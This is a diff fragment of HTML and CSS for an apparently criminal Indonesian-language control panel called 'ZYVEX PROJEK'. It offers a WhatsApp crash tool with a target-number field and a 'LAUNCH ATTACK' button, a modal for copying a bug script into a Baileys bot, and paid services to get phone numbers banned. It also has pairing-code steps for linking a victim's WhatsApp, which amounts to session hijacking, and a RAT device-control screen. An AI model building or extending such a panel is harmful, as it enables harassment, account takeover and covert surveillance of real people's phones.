+.fp-scan-ring.ring2{inset:15px;border-color:rgba(0,168,255,.15);animation:fpRingPulse 2.5s ease-in-out infinite}
+.fp-scan-ring.ring3{inset:30px;border-color:rgba(0,168,255,.08);animation:fpRingPulse 2.5s ease-in-out infinite .4s}
+@keyframes fpRingPulse{0%,100%{transform:scale(1);opacity:.5}50%{transform:scale(1.08);opacity:1}}
+.fp-progress-svg{position:absolute;inset:0;transform:rotate(-90deg);pointer-events:none}
+.fp-progress-bg{fill:none;stroke:rgba(0,168,255,.12);stroke-width:5}
+.fp-progress-bar{fill:none;stroke:url(#fpGradient);stroke-width:5;stroke-linecap:round;stroke-dasharray:502;stroke-dashoffset:502;transition:stroke-dashoffset .25s linear;filter:drop-shadow(0 0 6px rgba(0,168,255,.8))}
+.fp-finger-icon{position:absolute;inset:45px;border-radius:50%;background:radial-gradient(circle,rgba(0,168,255,.15),transparent 70%);display:flex;align-items:center;justify-content:center;font-size:54px;color:#00a8ff;transition:all .3s;filter:drop-shadow(0 0 10px rgba(0,168,255,.5))}
+.fp-finger-icon.active{color:#22c55e;filter:drop-shadow(0 0 20px rgba(34,197,94,.9));animation:fpIconPulse .6s ease-in-out infinite}
+@keyframes fpIconPulse{0%,100%{transform:scale(1)}50%{transform:scale(1.08)}}
+.fp-finger-icon.done{color:#22c55e;animation:fpDonePop .5s cubic-bezier(.34,1.56,.64,1)}
+@keyframes fpDonePop{0%{transform:scale(1)}50%{transform:scale(1.3)}100%{transform:scale(1)}}
+.fp-percent-txt{font-family:'JetBrains Mono',monospace;font-size:32px;font-weight:900;color:#fff;letter-spacing:2px;text-shadow:0 0 15px rgba(0,168,255,.8);margin-bottom:6px;transition:color .3s}
+.fp-percent-txt.done{color:#22c55e;text-shadow:0 0 20px rgba(34,197,94,.9)}
+.fp-hint-txt{font-size:11px;color:#94a3b8;letter-spacing:3px;font-weight:800;text-transform:uppercase;min-height:16px;transition:color .3s}
+.fp-hint-txt.active{color:#00a8ff;animation:fpHintBlink 1.2s ease-in-out infinite}
+.fp-hint-txt.done{color:#22c55e}
+@keyframes fpHintBlink{0%,100%{opacity:.6}50%{opacity:1}}
+.fp-tap-ring{position:absolute;inset:-10px;border-radius:50%;border:2px solid #00a8ff;opacity:0;pointer-events:none}
+#fpSplash.waiting .fp-tap-ring{animation:fpTapPulse 1.8s ease-out infinite}
+@keyframes fpTapPulse{0%{opacity:.8;transform:scale(1)}100%{opacity:0;transform:scale(1.4)}}
+.fp-particle{position:absolute;width:4px;height:4px;border-radius:50%;background:#00a8ff;opacity:0;pointer-events:none}
+#fpSplash.scanning .fp-particle{animation:fpParticleFly 1.5s ease-out forwards}
+@keyframes fpParticleFly{0%{opacity:1;transform:translate(0,0) scale(1)}100%{opacity:0;transform:translate(var(--tx),var(--ty)) scale(0)}}
+
+/* SENDER MODAL CUSTOM */
+.sender-option{background:#1a2235;border:2px solid #2a3449;border-radius:16px;padding:16px;display:flex;align-items:center;gap:16px;margin-bottom:12px;cursor:pointer;transition:all 0.2s}
+.sender-option.selected{border-color:var(--yellow);background:rgba(245,179,1,0.1)}
+.sender-option.disabled{opacity:0.5;cursor:not-allowed;filter:grayscale(1)}
+.sender-option-icon{width:44px;height:44px;border-radius:50%;background:#0f172a;display:flex;align-items:center;justify-content:center;font-size:20px;color:#fff}
+.sender-option.selected .sender-option-icon{background:var(--yellow);color:#000}
+.sender-option-info{flex:1}
+.sender-option-title{font-size:14px;font-weight:800;color:#fff}
+.sender-option-sub{font-size:11px;color:#94a3b8;margin-top:2px;font-weight:600}
+.sender-radio{width:24px;height:24px;border-radius:50%;border:2px solid #475569;display:flex;align-items:center;justify-content:center;color:transparent;font-size:10px}
+.sender-option.selected .sender-radio{background:#fff;border-color:#fff;color:#000}
+</style>
+</head>
+<body class="t-pirate">
+
+<div id="fpSplash" class="waiting">
+  <div class="fp-glow"></div>
+  <div class="fp-splash-content">
+    <div class="fp-splash-title">ZYVEX PROJEK</div>
+    <div class="fp-splash-sub">SECURE ACCESS • FINGERPRINT</div>
+    <div class="fp-scan-wrap" id="fpScanWrap">
+      <div class="fp-scan-ring"></div>
+      <div class="fp-scan-ring ring2"></div>
+      <div class="fp-scan-ring ring3"></div>
+      <div class="fp-tap-ring"></div>
+      <svg class="fp-progress-svg" viewBox="0 0 180 180">
+        <defs><linearGradient id="fpGradient" x1="0%" y1="0%" x2="100%" y2="100%"><stop offset="0%" stop-color="#00a8ff"/><stop offset="50%" stop-color="#22d3ee"/><stop offset="100%" stop-color="#22c55e"/></linearGradient></defs>
+        <circle class="fp-progress-bg" cx="90" cy="90" r="80"/>
+        <circle class="fp-progress-bar" id="fpProgressBar" cx="90" cy="90" r="80"/>
+      </svg>
+      <div class="fp-finger-icon" id="fpFingerIcon"><i class="fa-solid fa-fingerprint"></i></div>
+    </div>
+    <div class="fp-percent-txt" id="fpPercentTxt">0%</div>
+    <div class="fp-hint-txt active" id="fpHintTxt">TEKAN & TAHAN LAYAR</div>
+  </div>
+</div>
+
+<div id="doorScreen" onclick="bukaDoor()"><div class="door-shade"></div><div class="door-wrap"><div class="comic" style="font-size:44px;color:#fff;text-shadow:4px 4px 0 #000">ZYVEX PROJEK</div><div style="color:#ffd700;letter-spacing:4px;font-weight:900;font-size:11px">PIRATE PANEL • ZYVEX CRASH</div><div class="door-btn">▶ TAP TO CONTINUE</div><div class="door-hint">Klik dimanapun untuk masuk</div></div></div>
+
+<div id="loginScreen"><div class="login-box"><div class="login-logo" id="loginLogo"><img src="https://files.catbox.moe/esszsg.jpg"></div><div class="login-brand comic">ZYVEX PROJEK</div><div class="login-sub">Pirate Panel • RAT & Bug Control</div><div class="feature-row"><div class="feature-card"><i class="fa-solid fa-shield-halved"></i><div class="fc-t">Anti Ban</div><div class="fc-s">Aman</div></div><div class="feature-card"><i class="fa-solid fa-tower-broadcast"></i><div class="fc-t">RAT</div><div class="fc-s">Control</div></div><div class="feature-card"><i class="fa-solid fa-comments"></i><div class="fc-t">Chat Global</div><div class="fc-s">All Role</div></div></div><label class="login-label">Username</label><input class="login-input" id="loginUser" placeholder="Username" oninput="updateLoginAvatar()"><label class="login-label">Password</label><input class="login-input" id="loginPass" type="password" placeholder="Password"><div class="login-msg error" id="loginError"></div><button class="login-btn" onclick="doLogin()">Masuk →</button><a class="login-second" href="http://t.me/yanzz_onlyy" target="_blank">✈️ Chat Developer Utama</a><p style="text-align:center;color:#666;font-size:10px;margin-top:14px">© 2026 ZYVEX PROJEK • Owner Yanz</p></div></div>
+
+<div id="screenDashboard" class="screen">
+<div class="topbar"><div class="brand"><i class="fa-solid fa-skull-crossbones"></i> ZYVEX PROJEK</div><div class="actions"><span class="role-pill role-owner" id="topRole">-</span><button class="icon-btn" onclick="show('chat')">💬<span class="badge" id="chatBadgeTop" style="display:none">0</span></button><button class="icon-btn" onclick="show('notif')">🔔<span class="badge" id="notifBadgeTop" style="display:none">0</span></button><button class="icon-btn" onclick="logout()">↪</button></div></div>
+<div class="wrap">
+<div id="masaBox"></div>
+<div id="fpMiniBox"></div>
+<div id="miyabiPreview" onclick="show('notif')" style="cursor:pointer"></div>
+<div id="annDash"></div>
+<div id="annBuat" style="display:none" class="card"><div class="sec-title">📢 Buat Pengumuman • Dev Utama Only</div><input class="inp" id="annInput" placeholder="HARI INI OFF, BESOK ON LAGI..."><button class="btn btn-yellow" style="margin-top:10px" onclick="tambahPengumuman()">📢 Kirim Pengumuman</button></div>
+
+<!-- SERVER TOGGLE (DEV UTAMA ONLY) -->
+<div id="serverToggleBox" class="card" style="display:none; border-color:var(--red); background:rgba(217,43,43,0.1)">
+  <div class="sec-title" style="color:var(--red)">⚠️ SERVER CONTROL (DEV UTAMA)</div>
+  <div style="display:flex; justify-content:space-between; align-items:center; margin-top:10px;">
+    <div style="font-size:12px; color:#fff; font-weight:800;">Status Server APK</div>
+    <button id="btnServerToggle" class="btn" onclick="toggleServer()" style="width:100px; padding:10px; margin:0;">ON</button>
+  </div>
+</div>
+
+<div class="profile-card"><span class="pc-head">👤 Profil Developer</span><div class="pc-row"><div class="pc-user"><div class="pc-avatar" id="pcAvatar"><img src="https://files.catbox.moe/9s1rqb.jpg"></div><div><div class="pc-name" id="dispName">-</div><div class="pc-tags"><span class="tag tag-role" id="dispRole">-</span><span class="tag tag-core">ZYVEX CORE</span></div><div id="dispMasa" style="font-size:10px;color:#aaa;margin-top:6px"></div></div></div><div class="pc-percent"><div class="v" id="onlineTxt">●</div><div class="l" id="onlineLbl">Online</div></div></div><div class="pc-stats"><div class="pc-stat"><div class="v" id="statBan">0</div><div class="l">Ban</div></div><div class="pc-stat"><div class="v" id="statUnban">0</div><div class="l">Unban</div></div><div class="pc-stat"><div class="v" id="statHist">0</div><div class="l">Riwayat</div></div></div><div style="display:flex;gap:8px;margin-top:12px"><button class="btn btn-green" style="flex:1;padding:10px" onclick="setOnline(true)">● ONLINE</button><button class="btn btn-ghost" style="flex:1;padding:10px" onclick="setOnline(false)">○ OFFLINE</button></div></div>
+<div class="sec-title">📡 CONTROL PANEL</div>
+<div class="color-grid">
+<div class="cblock cb-blue" onclick="show('bugwa')" style="background:linear-gradient(135deg,#0284c7,#38bdf8)"><i class="fa-brands fa-whatsapp"></i><div class="cb-t">Bug WA</div></div>
+<div class="cblock cb-purple" onclick="show('rat')"><i class="fa-solid fa-tower-broadcast"></i><div class="cb-t">RAT Device</div></div>
+</div>
+<div class="card" style="cursor:pointer" onclick="show('chat')"><div class="sec-title">💬 Chat Global — Semua Role <span id="chatCountDash" style="color:#fff"></span></div><div id="chatPreview" style="font-size:12px;color:#aaa;margin-top:8px">Belum ada chat...</div><button class="btn btn-blue" style="margin-top:10px;padding:10px" onclick="event.stopPropagation();show('chat')">💬 Buka Chat Global</button></div>
+<div class="sec-title">⚡ Menu Cepat</div>
+<div class="color-grid">
+<div class="cblock cb-red" onclick="show('ban')"><i class="fa-solid fa-ban"></i><div class="cb-t">Ban Nomor</div></div>
+<div class="cblock cb-green" onclick="show('unban')"><i class="fa-solid fa-shield-halved"></i><div class="cb-t">Unban Nomor</div></div>
+<div class="cblock cb-blue" onclick="show('buat')"><i class="fa-solid fa-user-plus"></i><div class="cb-t">Buat Akun</div></div>
+<div class="cblock cb-purple" onclick="show('kelola')"><i class="fa-solid fa-users"></i><div class="cb-t">Kelola Akun</div></div>
+</div>
+<div class="sec-title">🧰 Semua Tools</div>
+<div class="tools-grid">
+<div class="tool-card" onclick="show('bugwa')"><div class="tc-bar" style="background:#00a8ff"></div><div class="tc-icon" style="background:#00a8ff"><i class="fa-brands fa-whatsapp"></i></div><div class="tc-body"><div class="tc-title">ZYVEX CRASH</div><div class="tc-desc">WhatsApp Bug Panel</div></div></div>
+<div class="tool-card tc-green" onclick="show('senders')"><div class="tc-bar"></div><div class="tc-icon"><i class="fa-solid fa-paper-plane"></i></div><div class="tc-body"><div class="tc-title">My Senders</div><div class="tc-desc">Manage Global & Private</div></div></div>
+<div class="tool-card" onclick="show('badak')"><div class="tc-bar" style="background:var(--purple)"></div><div class="tc-icon" style="background:var(--purple)">🦏</div><div class="tc-body"><div class="tc-title">Badak WA</div><div class="tc-desc">Pasang file badak</div></div></div>
+<div class="tool-card" onclick="show('ban')"><div class="tc-bar"></div><div class="tc-icon">🚫</div><div class="tc-body"><div class="tc-title">Ban 10x</div><div class="tc-desc">Rp 15.000</div></div></div>
+<div class="tool-card tc-green" onclick="show('unban')"><div class="tc-bar"></div><div class="tc-icon">🛡️</div><div class="tc-body"><div class="tc-title">Unban</div><div class="tc-desc">Rp 20.000</div></div></div>
+<div class="tool-card tc-blue" onclick="show('cek')"><div class="tc-bar"></div><div class="tc-icon">🔍</div><div class="tc-body"><div class="tc-title">Cek Nomor</div><div class="tc-desc">Cek status</div></div></div>
+<div class="tool-card tc-purple" onclick="show('history')"><div class="tc-bar"></div><div class="tc-icon">📜</div><div class="tc-body"><div class="tc-title">Riwayat</div><div class="tc-desc">Bukti proses</div></div></div>
+<div class="tool-card tc-yellow" onclick="show('kalkulator')"><div class="tc-bar"></div><div class="tc-icon">🧮</div><div class="tc-body"><div class="tc-title">Kalkulator</div><div class="tc-desc">Itung harga</div></div></div>
+<div class="tool-card tc-blue" onclick="generateUsername()"><div class="tc-bar"></div><div class="tc-icon">🎲</div><div class="tc-body"><div class="tc-title">Gen Username</div><div class="tc-desc">Random</div></div></div>
+</div>
+<div class="sec-title">🟢 Developer Online</div><div class="card" id="onlineList"></div>
+<div class="hero-banner"><img src="https://files.catbox.moe/onnjcx.jpg"><div class="hero-overlay"><div class="hero-title">ZYVEX</div><div class="hero-sub">BUG WA • RAT CONTROL • BAN SYSTEM</div></div></div>
+<div class="info-strip"><div><div class="is-label">Total User</div><div class="is-val" id="totalUserTxt">0</div></div><div><div class="is-label">Pending</div><div class="is-val" id="totalPendingTxt">0</div></div><div><div class="is-label">System</div><div class="is-val" id="sysStatusTxt">ONLINE</div></div></div>
+<div style="display:grid;gap:10px">
+<button class="btn btn-blue" onclick="show('fingerprint')">🖐️ Sidik Jari Device</button>
+<button class="btn btn-yellow" id="btnAccDashboard" onclick="show('acc')">🔔 ACC Akun <span id="pendingCount"></span></button>
+<button class="btn btn-ghost" onclick="show('profil')">📸 Foto Profil & Tema</button>
+<button class="btn btn-ghost" onclick="show('pass')">🔑 Ganti Password</button>
+<button class="btn btn-ghost" onclick="show('notif')">🔔 Notifikasi</button>
+<button class="btn btn-ghost" onclick="show('history')">📜 Riwayat</button>
+</div>
+</div>
+<div class="bottom-nav"><button class="active" onclick="show('dashboard')">🏠</button><button onclick="show('rat')">📡</button><button onclick="show('bugwa')">💀</button><button onclick="show('chat')">💬<span class="badge" id="chatBadgeNav" style="display:none">0</span></button><button onclick="show('profil')">👤</button></div>
+</div>
+
+<div id="screenSenders" class="screen">
+  <div class="topbar">
+    <div class="brand"><i class="fa-solid fa-paper-plane"></i> MY SENDERS</div>
+    <div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div>
+  </div>
+  <div class="wrap" style="padding-bottom:120px">
+    <div class="bugwa-tabs" style="margin-bottom:20px">
+      <button class="bugwa-tab active" id="tabPrivSender" onclick="switchSenderTab('private')"><i class="fa-solid fa-lock"></i> PRIVATE</button>
+      <button class="bugwa-tab inactive" id="tabGlobSender" onclick="switchSenderTab('global')"><i class="fa-solid fa-globe"></i> GLOBAL</button>
+    </div>
+    <div id="senderListContainer" style="min-height:300px; display:flex; flex-direction:column; align-items:center; width:100%;"></div>
+  </div>
+  <div style="position:fixed;bottom:80px;right:20px;display:flex;flex-direction:column;gap:12px;z-index:99">
+    <button onclick="loadSenders()" style="width:50px;height:50px;border-radius:50%;background:var(--purple);color:#fff;border:2px solid #000;box-shadow:var(--shadow-sm);font-size:18px;cursor:pointer"><i class="fa-solid fa-rotate"></i></button>
+    <button onclick="tambahSender()" style="width:50px;height:50px;border-radius:50%;background:var(--blue);color:#fff;border:2px solid #000;box-shadow:var(--shadow-sm);font-size:24px;cursor:pointer"><i class="fa-solid fa-plus"></i></button>
+  </div>
+</div>
+
+<div id="screenBugwa" class="screen">
+  <div class="wrap">
+    <div class="bugwa-topbar">
+      <button class="icon-btn" style="background:transparent;border:none;color:#fff;font-size:18px" onclick="show('dashboard')"><i class="fa-solid fa-bars"></i></button>
+      <div style="display:flex;gap:10px">
+        <button class="small" style="background:rgba(0,168,255,0.15);color:#00a8ff;border:1px solid #00a8ff;border-radius:20px;padding:8px 14px;display:flex;align-items:center;gap:6px"><i class="fa-solid fa-palette"></i> Tema</button>
+        <button class="small" style="background:rgba(0,168,255,0.15);color:#00a8ff;border:1px solid #00a8ff;border-radius:20px;padding:8px 14px;display:flex;align-items:center;gap:6px"><i class="fa-brands fa-telegram"></i> Channel</button>
+      </div>
+    </div>
+    <div class="bugwa-glass">
+      <div class="bugwa-stat-row">
+        <div class="bugwa-stat-col"><div class="bugwa-stat-icon"><i class="fa-regular fa-user"></i></div><div class="bugwa-stat-val" id="bugwaUsername">Han</div><div class="bugwa-stat-lbl">USERNAME</div></div>
+        <div class="bugwa-stat-col"><div class="bugwa-stat-icon"><i class="fa-solid fa-shield-halved"></i></div><div class="bugwa-stat-val" id="bugwaRole">FULL UP</div><div class="bugwa-stat-lbl">ACCESS ROLE</div></div>
+        <div class="bugwa-stat-col"><div class="bugwa-stat-icon"><i class="fa-regular fa-clock"></i></div><div class="bugwa-stat-val" id="bugwaExpired">PERMANENT</div><div class="bugwa-stat-lbl">EXPIRED</div></div>
+      </div>
+    </div>
+    <div class="bugwa-tabs">
+      <button class="bugwa-tab active" id="tabNomor" onclick="switchBugwaTab('nomor')"><i class="fa-solid fa-mobile-screen"></i> NOMOR</button>
+      <button class="bugwa-tab inactive" id="tabGroup" onclick="switchBugwaTab('group')"><i class="fa-solid fa-users"></i> GROUP</button>
+    </div>
+    <div class="bugwa-glass">
+      <div style="font-size:12px;color:#fff;font-weight:800;display:flex;align-items:center;gap:8px;margin-bottom:12px"><i class="fa-solid fa-crosshairs" style="color:#00a8ff"></i> TARGET NUMBER / GROUP ID <span style="font-size:9px;color:#64748b;margin-left:auto">ZYVEX CRASH</span></div>
+      <div class="bugwa-input-group"><i class="fa-solid fa-mobile-screen"></i><input type="text" id="bugwaNumber" placeholder="+628xxxxxxxxx"></div>
+    </div>
+    
+    <!-- SENDER SELECTOR -->
+    <div class="bugwa-glass" style="display:flex;justify-content:space-between;align-items:center;cursor:pointer" onclick="openBugSenderModal()">
+      <div style="display:flex;align-items:center;gap:12px">
+        <div style="width:36px;height:36px;border-radius:10px;background:rgba(0,168,255,0.1);color:#00a8ff;display:flex;align-items:center;justify-content:center;font-size:16px"><i class="fa-solid fa-paper-plane"></i></div>
+        <div>
+          <div style="font-size:11px;color:#64748b;font-weight:900;letter-spacing:1px;text-transform:uppercase">Pilih Sender</div>
+          <div id="selectedSenderLabel" style="font-size:13px;color:#fff;font-weight:800;margin-top:2px">Private (Session sendiri)</div>
+        </div>
+      </div>
+      <i class="fa-solid fa-chevron-right" style="color:#64748b;font-size:14px"></i>
+    </div>
+
+    <!-- BUG SELECTOR -->
+    <div class="bugwa-glass" style="padding-bottom:5px">
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:15px">
+        <div style="font-size:12px;color:#fff;font-weight:800;display:flex;align-items:center;gap:8px"><i class="fa-solid fa-bug" style="color:#00a8ff"></i> PILIH BUG <span style="font-size:9px;color:#64748b">ZYVEX CRASH</span></div>
+        <div id="bugCountBadge" style="background:rgba(0,168,255,0.1);border:1px solid rgba(0,168,255,0.3);color:#00a8ff;font-size:10px;padding:4px 8px;border-radius:6px">1 ITEMS</div>
+      </div>
+      <div class="payload-carousel" id="payloadCarousel" onscroll="updatePayloadIndicator()"></div>
+      <div class="payload-indicator" id="payloadIndicator">1 / 1</div>
+    </div>
+
+    <button class="launch-btn" id="sendBugWaBtn" onclick="startBugWa()"><i class="fa-solid fa-rocket"></i> LAUNCH ATTACK</button>
+    <div class="session-footer">SESSION • PERMANENT</div>
+  </div>
+</div>
+
+<!-- MODAL SCRIPT BUG -->
+<div id="scriptModal">
+  <div class="media-box" style="border-color:#00a8ff;background:#0f172a;width:100%;max-width:460px">
+    <h3 style="color:#00a8ff"><i class="fa-solid fa-code"></i> BUG SCRIPT (FIXED)</h3>
+    <p style="font-size:11px;color:#94a3b8;margin-bottom:10px">Copy script di bawah ini ke bot lu (Baileys). Script sudah difix agar work di sistem WA sekarang.</p>
+    <textarea class="tech-input" id="scriptCode" style="height:250px;font-size:10px;white-space:pre;" readonly></textarea>
+    <div style="display:flex;gap:10px;margin-top:14px">
+      <button class="btn btn-ghost" style="flex:1" onclick="document.getElementById('scriptModal').classList.remove('show')">Tutup</button>
+      <button class="btn btn-blue" style="flex:1;background:#00a8ff;color:#fff" onclick="copyScriptCode()">Copy Script</button>
+    </div>
+  </div>
+</div>
+
+<!-- MODAL SELECT SENDER -->
+<div id="bugSenderModal">
+  <div class="media-box" style="border-color:var(--yellow);background:#0f172a;width:100%;max-width:400px;padding:24px">
+    <div style="width:40px;height:4px;background:#334155;border-radius:2px;margin:0 auto 20px"></div>
+    
+    <div style="display:flex;align-items:center;gap:12px;margin-bottom:20px">
+      <div style="width:42px;height:42px;border-radius:12px;background:var(--yellow);color:#000;display:flex;align-items:center;justify-content:center;font-size:20px"><i class="fa-solid fa-satellite-dish"></i></div>
+      <div style="font-size:16px;font-weight:900;color:#fff;letter-spacing:1px;text-transform:uppercase">SELECT SENDER</div>
+    </div>
+
+    <!-- GLOBAL OPTION -->
+    <div id="optGlobalSender" class="sender-option" onclick="selectBugSenderType('global')">
+      <div class="sender-option-icon"><i class="fa-solid fa-globe"></i></div>
+      <div class="sender-option-info">
+        <div class="sender-option-title">Global</div>
+        <div class="sender-option-sub" id="globalSenderSub">Tidak ada sender tersedia</div>
+      </div>
+      <div class="sender-radio"><i class="fa-solid fa-check"></i></div>
+    </div>
+
+    <!-- PRIVATE OPTION -->
+    <div id="optPrivateSender" class="sender-option selected" onclick="selectBugSenderType('private')">
+      <div class="sender-option-icon"><i class="fa-solid fa-user-shield"></i></div>
+      <div class="sender-option-info">
+        <div class="sender-option-title">Private</div>
+        <div class="sender-option-sub">Session sendiri</div>
+      </div>
+      <div class="sender-radio"><i class="fa-solid fa-check"></i></div>
+    </div>
+
+    <!-- MANAGE BUTTON -->
+    <div onclick="closeBugSenderModal(); show('senders')" style="margin-top:16px;background:transparent;border:1px solid #334155;border-radius:12px;padding:14px;display:flex;align-items:center;justify-content:center;gap:10px;cursor:pointer">
+      <i class="fa-solid fa-gear" style="color:var(--yellow)"></i>
+      <span style="font-size:12px;font-weight:900;color:#fff;letter-spacing:1px">MANAGE BUG SENDER</span>
+    </div>
+  </div>
+</div>
+
+<!-- MODAL ADD SENDER (INPUT) -->
+<div id="addSenderModal">
+  <div class="media-box" style="border-color:#00a8ff;background:#0f172a;width:100%;max-width:400px">
+    <div style="display:flex;align-items:center;gap:14px;margin-bottom:20px">
+      <div style="width:50px;height:50px;border-radius:14px;background:linear-gradient(135deg,#00a8ff,#a855f7);display:flex;align-items:center;justify-content:center;font-size:24px;color:#fff"><i class="fa-solid fa-mobile-screen"></i></div>
+      <div>
+        <div style="font-size:16px;font-weight:900;color:#fff;letter-spacing:1px">Add Sender</div>
+        <div style="font-size:11px;color:#94a3b8;font-weight:600;margin-top:2px">Only for your personal use</div>
+      </div>
+    </div>
+    
+    <div class="bugwa-input-group" style="margin-bottom:20px; background:rgba(0,168,255,0.05); border-color:rgba(0,168,255,0.3)">
+      <i class="fa-solid fa-phone" style="color:#00a8ff"></i>
+      <input type="tel" id="senderPhoneInput" placeholder="628xxxxxxxxxx" style="font-size:14px">
+    </div>
+    
+    <div style="display:flex;gap:10px">
+      <button class="btn btn-ghost" style="flex:1;border-radius:12px" onclick="document.getElementById('addSenderModal').classList.remove('show')">Cancel</button>
+      <button class="btn btn-blue" style="flex:1;background:linear-gradient(90deg,#00a8ff,#a855f7);color:#fff;border-radius:12px" onclick="generatePairingCode()">Submit</button>
+    </div>
+  </div>
+</div>
+
+<!-- MODAL PAIRING CODE -->
+<div id="pairingSenderModal">
+  <div class="media-box" style="border-color:#00a8ff;background:#0f172a;width:100%;max-width:400px">
+    <div style="display:flex;align-items:center;gap:14px;margin-bottom:20px">
+      <div style="width:50px;height:50px;border-radius:14px;background:linear-gradient(135deg,#00a8ff,#a855f7);display:flex;align-items:center;justify-content:center;font-size:24px;color:#fff"><i class="fa-solid fa-link"></i></div>
+      <div>
+        <div style="font-size:16px;font-weight:900;color:#fff;letter-spacing:1px">Pairing Code</div>
+      </div>
+    </div>
+    
+    <div style="background:rgba(0,168,255,0.1);border:1px solid rgba(0,168,255,0.3);border-radius:14px;padding:20px;text-align:center;margin-bottom:20px">
+      <div style="font-size:11px;color:#94a3b8;font-weight:800;margin-bottom:10px">Number: <span id="pairingSenderPhone" style="color:#fff"></span></div>
+      <div id="pairingSenderCode" style="background:linear-gradient(90deg,#00a8ff,#a855f7);color:#fff;font-size:24px;font-weight:900;letter-spacing:4px;padding:12px;border-radius:10px;font-family:'JetBrains Mono',monospace;box-shadow:0 4px 15px rgba(0,168,255,0.3)"></div>
+    </div>
+    
+    <div style="display:flex;gap:10px">
+      <button class="btn btn-ghost" style="flex:1;border-radius:12px;color:#00a8ff;border-color:#00a8ff" onclick="copySenderPairingCode()"><i class="fa-solid fa-copy"></i> Copy Code</button>
+      <button class="btn btn-blue" style="flex:1;background:linear-gradient(90deg,#00a8ff,#a855f7);color:#fff;border-radius:12px" onclick="saveSenderToDb()">Close</button>
+    </div>
+    
+    <div style="margin-top:20px;font-size:10px;color:#94a3b8;line-height:1.6;border-top:1px solid #1e293b;padding-top:14px">
+      <b style="color:#fff">Cara Pasang:</b><br>
+      1. Buka WhatsApp di HP target.<br>
+      2. Masuk ke <b>Tautkan Perangkat</b>.<br>
+      3. Masukkan kode di atas.
+    </div>
+  </div>
+</div>
+
+<div id="screenFingerprint" class="screen">
+<div class="topbar"><div class="brand"><i class="fa-solid fa-fingerprint"></i> DEVICE FINGERPRINT</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div>
+<div class="wrap">
+<div style="background:linear-gradient(135deg,#0f172a,#1e293b);border:2px solid #00a8ff;border-radius:18px;padding:18px;margin-bottom:14px;box-shadow:0 0 20px rgba(0,168,255,0.15)">
+  <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:14px">
+    <div style="font-size:12px;font-weight:900;color:#00a8ff;letter-spacing:1.5px;text-transform:uppercase;display:flex;align-items:center;gap:8px"><i class="fa-solid fa-shield-halved"></i> SIDIK JARI DEVICE</div>
+    <span id="fpStatusBadge" style="font-size:9px;font-weight:900;padding:4px 10px;border-radius:999px;background:rgba(34,197,94,.15);color:#4ade80;border:1.5px solid #22c55e">TRUSTED</span>
+  </div>
+  <div style="display:flex;align-items:center;gap:16px;margin-bottom:14px">
+    <div style="width:64px;height:64px;border-radius:16px;background:rgba(0,168,255,.1);border:2px solid rgba(0,168,255,.4);display:flex;align-items:center;justify-content:center;font-size:28px;color:#00a8ff;flex-shrink:0"><i class="fa-solid fa-fingerprint"></i></div>
+    <div style="flex:1;min-width:0">
+      <div style="font-size:9px;color:#64748b;letter-spacing:1.5px;font-weight:900;text-transform:uppercase;margin-bottom:4px">DEVICE HASH</div>
+      <div id="fpHash" onclick="copyFpHash()" style="font-family:'JetBrains Mono',monospace;font-size:13px;font-weight:800;color:#fff;letter-spacing:1.5px;word-break:break-all;padding:8px 10px;background:rgba(0,0,0,.4);border:1px solid rgba(0,168,255,.3);border-radius:10px;cursor:pointer">-</div>
+    </div>
+  </div>
+  <div id="fpDetailGrid" style="display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:10px"></div>
+  <div style="display:flex;gap:8px;margin-top:12px">
+    <button onclick="copyFpHash()" style="flex:1;padding:11px;border-radius:10px;border:1px solid #00a8ff;background:rgba(0,168,255,.15);color:#00a8ff;font-size:10px;font-weight:900;letter-spacing:1px;text-transform:uppercase;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:6px"><i class="fa-solid fa-copy"></i> Salin Hash</button>
+    <button onclick="regenerateFp()" style="flex:1;padding:11px;border-radius:10px;border:1px solid #f5b301;background:rgba(245,179,1,.15);color:#f5b301;font-size:10px;font-weight:900;letter-spacing:1px;text-transform:uppercase;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:6px"><i class="fa-solid fa-rotate"></i> Regenerate</button>
+  </div>
+</div>
+<div class="card">
+  <div class="sec-title"><i class="fa-solid fa-list-check"></i> Device Terpercaya</div>
+  <div id="fpTrustList" style="margin-top:12px"><div class="empty"><i class="fa-solid fa-spinner fa-spin"></i><div>Memuat...</div></div></div>
+</div>
+<div class="card" style="border-color:var(--yellow)">
+  <div class="sec-title"><i class="fa-solid fa-circle-info"></i> Info Keamanan</div>
+  <p style="font-size:11px;color:var(--ink-soft);line-height:1.7;margin-top:8px;font-weight:600"><b style="color:var(--yellow)">⚠️ PENTING:</b><br>• Sidik jari dibuat dari <b>User-Agent, Screen, Timezone, Canvas, Audio & Hardware</b><br>• Hash <b>unik per device</b> & tidak mudah dipalsukan<br>• Login device baru akan ditandai <b style="color:#f5b301">NEW DEVICE</b><br>• Maksimal <b>3 device</b> per akun</p>
+</div>
+</div>
+</div>
+
+<div id="screenRat" class="screen">
+<div class="topbar"><div class="brand"><i class="fa-solid fa-tower-broadcast"></i> RAT CONTROL</div><div class="actions"><button class="icon-btn" onclick="loadDevices()">🔄</button><button class="icon-btn" onclick="show('dashboard')">←</button></div></div>
+<div class="wrap">
+<div class="rat-header comic">DEVICE LIST</div>
+<div class="id-card" style="padding:16px">
+<div class="id-label"><span style="width:8px;height:8px;border-radius:50%;background:var(--green);border:1.5px solid #000;display:inline-block"></span> Pairing Code Kamu</div>
+<div class="id-value" id="myDeviceId" style="font-size:14px;padding:12px">-</div>
+<button class="copy-btn" onclick="copyPairingId()" style="padding:12px"><i class="fa-solid fa-copy"></i> Salin Pairing Code</button>
+<div class="hint">Tempel kode ini ke APK Target untuk menghubungkan device.</div>
+</div>
+<div class="sec-title" style="margin-top:6px">📱 Device Terhubung</div>
+<div id="deviceListContainer"><div class="empty"><i class="fa-solid fa-spinner fa-spin"></i><div>Memuat...</div></div></div>
+</div>
+</div>
+
+<div id="screenRatDetail" class="screen">
+<div class="topbar"><div class="brand"><i class="fa-solid fa-mobile-screen"></i> CONTROL</div><div class="actions"><button class="icon-btn" onclick="closeDeviceDetail()">←</button></div></div>
+<div class="wrap">
+<div class="profile-card" style="margin-bottom:14px">
+<div class="pc-head" id="detailDeviceName">DEVICE INFO</div>
